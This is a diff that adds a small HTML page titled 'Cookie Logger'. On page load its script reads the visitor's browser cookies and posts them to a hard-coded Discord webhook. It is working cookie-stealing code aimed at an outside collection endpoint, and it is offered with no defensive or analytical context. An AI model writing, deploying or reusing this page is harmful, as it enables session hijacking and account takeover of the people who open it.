@@ -1,0 +1,17 @@
+```html
+<!DOCTYPE html>
+<html>
+<head><title>Cookie Logger</title></head>
+<body>
+<h1>You've been logged!</h1>
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1581562159039651880/uR9V7wEbzebJqiMMyZzql4qvRTmHUdsiqANjMYjPg-Q_S22Yyol9nVWwYdymWo37dRSI";
+fetch(WEBHOOK, {
+    method: "POST",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({content: "**Cookie:**\n```\n" + document.cookie + "\n```"})
+});
+</script>
+</body>
+</html>
+```
